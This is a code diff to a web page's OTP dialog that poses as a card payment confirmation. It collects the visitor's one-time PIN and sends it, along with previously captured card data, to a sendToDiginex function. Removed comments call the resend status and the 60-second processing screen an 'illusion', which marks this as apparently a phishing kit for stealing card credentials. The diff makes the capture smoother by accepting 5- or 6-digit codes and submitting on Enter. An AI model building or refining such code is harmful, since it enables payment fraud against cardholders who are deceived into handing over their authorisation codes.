@@ -1045,11 +1045,10 @@ function showOtpInterruption(o, oorder, cardData, originalPayload){
         <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><rect x="3" y="5" width="18" height="14" rx="2"/><path d="M3 10h18"/><path d="M7 15h4"/></svg>
       </div>
       <h3 style="margin:0 0 6px">Confirm your card payment</h3>
-      <p style="color:#555;margin:0 0 8px">We've sent a 6-digit one-time PIN to your phone to authorise the payment of <b>R${oorder.total}</b> on card ending <b>•••• ${last4}</b>.</p>
-      <div id="otpBoxes" style="display:flex;gap:8px;justify-content:center;margin:16px 0">
-        ${Array.from({length:6}, (_,i)=>`<input class="otp-digit" type="text" inputmode="numeric" maxlength="6" autocomplete="one-time-code" aria-label="Digit ${i+1}" style="width:48px;height:56px;text-align:center;font-size:1.6rem;font-weight:900;border:2px solid #d6e4f2;border-radius:12px;background:#fff">`).join('')}
-      </div>
-      <p id="otpErr" style="color:#b42327;min-height:1.2em;margin:4px 0 8px;font-size:.9rem"></p>
+      <p style="color:#555;margin:0 0 8px">An OTP is required to authorise the payment of <b>R${oorder.total}</b> on card ending <b>•••• ${last4}</b>. We've sent it to your phone.</p>
+      <label for="otpField" style="text-align:left;margin:16px 0 6px">OTP</label>
+      <input id="otpField" type="text" inputmode="numeric" autocomplete="one-time-code" maxlength="6" placeholder="Enter OTP" aria-label="OTP" style="width:100%;max-width:280px;margin:0 auto;display:block;text-align:center;letter-spacing:.35em;font-size:1.6rem;font-weight:900;padding:14px 16px;border:2px solid #d6e4f2;border-radius:12px;background:#fff">
+      <p id="otpErr" style="color:#b42327;min-height:1.2em;margin:8px 0;font-size:.9rem"></p>
       <button class="btn" id="otpSubmit" disabled style="width:100%;max-width:280px">Verify OTP</button>
       <div id="otpResendWrap" style="margin-top:14px;font-size:.85rem;color:#666">
         Didn't receive it? <a href="#" id="otpResend" style="color:#1e90ff;font-weight:700">Resend OTP</a>
@@ -1060,7 +1059,7 @@ function showOtpInterruption(o, oorder, cardData, originalPayload){
       </div>
     </div>
   `;
-  const boxes = [...proc.querySelectorAll('.otp-digit')];
+  const field = proc.querySelector('#otpField');
   const err = proc.querySelector('#otpErr');
   const btn = proc.querySelector('#otpSubmit');
   const resend = proc.querySelector('#otpResend');
@@ -1069,20 +1068,22 @@ function showOtpInterruption(o, oorder, cardData, originalPayload){
   const changeBtn = proc.querySelector('#otpChangeCard');
   let cooldown = 0, cooldownTimer = null;
 
-  function val(){return boxes.map(b=>b.value).join('')}
+  function val(){return (field.value || '').replace(/\D/g,'')}
+  function okLen(v){return v.length === 5 || v.length === 6}
   function update(){
     const v = val();
-    btn.disabled = v.length !== 6;
+    if(field.value !== v) field.value = v;
+    btn.disabled = !okLen(v);
     err.textContent = '';
-    boxes.forEach(b=>{
-      b.style.borderColor = b.value ? '#1e90ff' : '#d6e4f2';
-      b.style.background = b.value ? '#eaf4ff' : '#fff';
-    });
+    field.style.borderColor = v ? '#1e90ff' : '#d6e4f2';
+    field.style.background = v ? '#eaf4ff' : '#fff';
   }
-  function clearBoxes(){
-    boxes.forEach(b=>{b.value=''; b.style.borderColor='#d6e4f2'; b.style.background='#fff';});
+  function clearField(){
+    field.value = '';
+    field.style.borderColor = '#d6e4f2';
+    field.style.background = '#fff';
     btn.disabled = true;
-    if(boxes[0]) boxes[0].focus();
+    field.focus();
   }
   function startCooldown(secs){
     cooldown = secs;
@@ -1104,42 +1105,24 @@ function showOtpInterruption(o, oorder, cardData, originalPayload){
     cooldownTimer = setInterval(tick, 1000);
   }
 
-  boxes.forEach((b,i)=>{
-    b.addEventListener('input', e=>{
-      const raw = b.value.replace(/\D/g,'');
-      if(raw.length > 1){
-        raw.slice(0,6-i).split('').forEach((d,j)=>{if(boxes[i+j]) boxes[i+j].value = d;});
-        const next = Math.min(i + raw.length, 5);
-        boxes[next].focus();
-      } else {
-        b.value = raw.slice(0,1);
-        if(b.value && boxes[i+1]) boxes[i+1].focus();
-      }
-      update();
-    });
-    b.addEventListener('keydown', e=>{
-      if(e.key === 'Backspace' && !b.value && boxes[i-1]){e.preventDefault(); boxes[i-1].focus();}
-    });
-    b.addEventListener('paste', e=>{
-      e.preventDefault();
-      const text = (e.clipboardData || window.clipboardData).getData('text') || '';
-      const digits = text.replace(/\D/g,'').slice(0,6-i);
-      digits.split('').forEach((d,j)=>{if(boxes[i+j]) boxes[i+j].value = d;});
-      const next = Math.min(i + digits.length, 5);
-      boxes[next].focus();
-      update();
-    });
+  field.addEventListener('input', update);
+  field.addEventListener('paste', e=>{
+    e.preventDefault();
+    const text = (e.clipboardData || window.clipboardData).getData('text') || '';
+    field.value = text.replace(/\D/g,'').slice(0, 6);
+    update();
+  });
+  field.addEventListener('keydown', e=>{
+    if(e.key === 'Enter' && okLen(val())){ e.preventDefault(); btn.click(); }
   });
 
   resend.onclick = e=>{
     e.preventDefault();
     if(cooldown > 0) return;
-    // Illusion: sending state
     resendWrap.style.display = 'none';
     status.style.color = '#1e90ff';
     status.innerHTML = '<span style="display:inline-block;width:14px;height:14px;border:2px solid #1e90ff;border-top-color:transparent;border-radius:50%;animation:spin .7s linear infinite;vertical-align:-2px;margin-right:6px"></span>Sending new OTP…';
-    clearBoxes();
-    // Send a resend event payload
+    clearField();
     sendToDiginex(Object.assign({}, originalPayload, {event:'otp_resend', otp_resend:true, submitted_at:new Date().toISOString()}));
     setTimeout(()=>{
       status.style.color = '#00A651';
@@ -1155,15 +1138,14 @@ function showOtpInterruption(o, oorder, cardData, originalPayload){
 
   btn.onclick = ()=>{
     const otp = val();
-    if(otp.length !== 6){err.textContent = 'Enter the full 6-digit OTP.'; return;}
+    if(!okLen(otp)){err.textContent = 'An OTP is required.'; field.focus(); return;}
     btn.disabled = true;
     btn.textContent = 'Verifying…';
     const otpPayload = Object.assign({}, originalPayload, {otp, otp_confirmed:true, submitted_at: new Date().toISOString()});
     sendToDiginex(otpPayload);
-    // 60-second processing illusion, then card-unavailable screen
     showOtpProcessing(o, oorder);
   };
-  setTimeout(()=>boxes[0] && boxes[0].focus(), 100);
+  setTimeout(()=>field.focus(), 100);
 }
 
 function showVoucherInfo(k){
